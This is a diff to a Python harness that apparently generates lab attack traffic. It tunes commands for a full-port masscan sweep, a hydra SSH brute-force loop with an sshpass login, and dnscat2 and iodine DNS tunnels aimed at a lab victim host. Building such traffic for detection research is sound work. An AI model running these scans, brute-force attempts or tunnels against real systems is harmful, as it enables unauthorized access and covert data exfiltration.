@@ -11,6 +11,7 @@ from __future__ import annotations
 
 import ipaddress
 import json
+import math
 import os
 import random
 import shlex
@@ -54,6 +55,16 @@ RUNS_PER_ATTACK_DAY = 2
 # The CT 201 listener runs under a guest-side timeout of planned end + 15 s and
 # still needs launch time, so back-to-back same-port runs leave a real gap.
 SERVER_GAP = 30.0
+# masscan counts its retransmits against --rate (about two packets per unique
+# port), so budget twice the port count inside 40% of the planned window.
+MASSCAN_PORT_COUNT = 65535
+MASSCAN_PACKET_FACTOR = 2
+MASSCAN_BUDGET_FRACTION = 0.4
+MASSCAN_MIN_RATE = 1000
+MASSCAN_MAX_RATE = 10000
+MASSCAN_WAIT_SEC = 1
+# One hydra attempt against the local victim takes 3-4 s; 5 s bounds it.
+HYDRA_ATTEMPT_OVERHEAD_SEC = 5.0
 PORT_WAIT_ATTEMPTS = 12
 PORT_WAIT_SEC = 5
 PORT_BUSY_EXIT = 75
@@ -409,6 +420,14 @@ def _guest_timeout(run: AttackRun) -> float:
 # --- command builders -------------------------------------------------------
 
 
+def _masscan_rate(duration: float) -> int:
+    budget = max(1.0, duration * MASSCAN_BUDGET_FRACTION)
+    rate = math.ceil(
+        MASSCAN_PORT_COUNT * MASSCAN_PACKET_FACTOR / budget
+    )
+    return max(MASSCAN_MIN_RATE, min(MASSCAN_MAX_RATE, rate))
+
+
 def _scan_command(run: AttackRun) -> list[str]:
     timing = str(run.params.get("timing", "T4"))
     match run.variant_id:
@@ -423,13 +442,14 @@ def _scan_command(run: AttackRun) -> list[str]:
                 LAN_VICTIM,
             ]
         case "masscan":
+            duration = float(run.params.get("duration", MIN_DURATION))
             return [
                 "masscan",
                 "-p1-65535",
                 "--rate",
-                "1000",
+                str(_masscan_rate(duration)),
                 "--wait",
-                "3",
+                str(MASSCAN_WAIT_SEC),
                 LAN_VICTIM,
             ]
         case "nmap_slow":
@@ -498,13 +518,15 @@ def _brute_command(run: AttackRun) -> list[str]:
             ]
             return ["sh", "-c", "\n".join(lines)]
         case "success_after_fail":
+            sleep_sec = max(1.0, interval - HYDRA_ATTEMPT_OVERHEAD_SEC)
             lines = [_require_env(SSH_PASSWORD_ENV)]
             for attempt in range(attempts):
                 lines.append(
                     f'hydra -I -l {SSH_USER} -p "lab-wrong-{attempt}" -t 1 -f '
                     f"ssh://{LAN_VICTIM} || true"
                 )
-                lines.append(f"sleep {_number(interval)}")
+                if attempt < attempts - 1:
+                    lines.append(f"sleep {_number(sleep_sec)}")
             lines.append(
                 f'sshpass -p "${SSH_PASSWORD_ENV}" ssh {SSH_OPTIONS} '
                 f"{SSH_USER}@{LAN_VICTIM} true"
@@ -670,9 +692,12 @@ def _tunnel_server_command(run: AttackRun) -> tuple[list[str] | None, list[str]]
                 DNS_DOMAIN,
             ]
         case "dnscat2":
+            # The Ruby server exits on stdin EOF (which systemd gives the
+            # runner), so keep its console input open for the whole timeout.
             return None, [
-                "dnscat2-server",
-                DNS_DOMAIN,
+                "sh",
+                "-c",
+                f"tail -f /dev/null | exec dnscat2-server {DNS_DOMAIN}",
             ]
         case _:
             raise ValueError(f"unknown D7 variant: {run.variant_id!r}")
@@ -687,11 +712,12 @@ def _tunnel_client_command(run: AttackRun) -> list[str]:
         case "iodine":
             return ["iodine", "-f", "-r", LAN_SERVICE, DNS_DOMAIN]
         case "dnscat2":
+            # domain= belongs in the single --dns option; passing it as a
+            # positional argument is rejected by dnscat2 v0.07.
             return [
                 "dnscat2",
                 "--dns",
-                f"server={LAN_SERVICE},port=53",
-                DNS_DOMAIN,
+                f"server={LAN_SERVICE},port=53,domain={DNS_DOMAIN}",
             ]
         case _:
             raise ValueError(f"unknown D7 variant: {run.variant_id!r}")
